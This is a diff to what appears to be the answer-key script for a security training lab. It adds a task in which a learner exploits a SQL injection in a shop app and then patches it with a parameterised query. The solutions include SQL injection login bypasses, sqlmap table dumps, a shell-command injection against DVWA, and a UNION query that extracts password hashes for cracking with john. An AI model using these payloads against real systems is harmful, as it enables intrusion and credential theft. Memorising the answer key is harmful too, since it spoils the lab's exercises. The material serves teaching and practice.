@@ -9,6 +9,8 @@ const IP = lab.readSession().targetIp;
 const SOC = lab.readSession().socIp;
 const W = '/usr/share/wordlists/dirb/common.txt';
 const U = `http://${IP}:8000`;
+// The patch a learner makes in the shop copy on the target: a parameterised query, then a restart.
+const LATA_PATCH = "sed -i -e 's|^        zapytanie = .*|        zapytanie = \"SELECT login FROM uzytkownicy WHERE login = ? AND haslo = ?\"|' -e 's|db.execute(zapytanie)|db.execute(zapytanie, (login, haslo))|' ~/sklep/sklep.py && sklep-start";
 const soc = (cmd) => `ssh_soc ${JSON.stringify(cmd).replace(/\$/g, '\\$')}`;
 const as = (user, cmd) => `ssh_as ${user} ${JSON.stringify(cmd).replace(/\$/g, '\\$')}`;
 // A complete penetration test report: six findings, the most serious first, with masked passwords.
@@ -105,6 +107,10 @@ const SOLVE = {
   'sqli.login': `curl -s --data-urlencode "login=' OR 1=1 -- " -d haslo=x ${U}/login`,
   'sqli.tabela': `sqlmap -u '${U}/produkt?id=1' --batch --flush-session --technique=BEU --tables`,
   'sqli.flaga': `sqlmap -u '${U}/produkt?id=1' --batch --technique=BEU --dump -T sekrety`,
+  'lata-sqli.gdzie': as('kursant', 'grep -n SELECT ~/sklep/sklep.py'),
+  'lata-sqli.atak': `curl -s --data-urlencode "login=' OR 1=1 -- " -d haslo=x http://${IP}:8001/login`,
+  'lata-sqli.lata': `${as('kursant', LATA_PATCH)}; lata-testu ${IP}`,
+  'lata-sqli.dlaczego': 'echo parametryzowane',
   'dvwa.admin': 'dvwa_login',
   'dvwa.flaga': `dvwa_login >/dev/null; curl -s -b /tmp/j --data-urlencode 'ip=127.0.0.1; cat /var/www/flag.txt' -d Submit=Submit http://${IP}/vulnerabilities/exec/`,
   'dvwa.gordon': `dvwa_login >/dev/null; curl -s -b /tmp/j -G http://${IP}/vulnerabilities/sqli/ --data-urlencode "id=1' UNION SELECT user, password FROM users -- " -d Submit=Submit | grep -oP "gordonb<br />Surname: \\K[0-9a-f]{32}" | head -1 | sed 's/^/gordonb:/' > g.txt; john --format=raw-md5 --wordlist=/usr/share/john/password.lst g.txt >/dev/null 2>&1; john --show --format=raw-md5 g.txt`,
